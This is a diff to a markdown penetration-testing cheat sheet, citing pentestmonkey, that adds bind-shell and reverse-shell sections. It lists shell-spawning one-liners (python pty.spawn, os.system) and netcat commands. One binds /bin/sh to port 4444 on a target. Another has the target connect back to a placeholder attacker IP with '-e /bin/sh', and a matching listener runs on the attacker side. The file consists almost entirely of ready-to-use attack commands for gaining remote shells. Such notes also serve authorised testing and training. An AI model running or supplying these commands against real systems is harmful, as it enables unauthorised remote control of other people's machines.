@@ -1,6 +1,6 @@
 http://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet
 
-## Reverse Shell Spawning From The Target Machine
+## Shell Spawning From The Target Machine
 
 * python -c 'import pty; pty.spawn("/bin/sh")'
 * echo os.system('/bin/bash')
@@ -20,5 +20,16 @@ http://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet
 
 ## Bind Shell
 
-From Targe
-nc -lvp 4444 -e /bin/sh
+**From Target Machine**
+* nc -lvp 4444 -e /bin/sh
+
+**From Attacker Machine**
+* nc IP-OF-TARGET 4444
+
+## Revershe Shell
+**From Target Machine**
+* nc IP-OF-ATTACKER 4444 -e /bin/sh
+
+**From Attacker Machine**
+* nc -lvp 4444
+
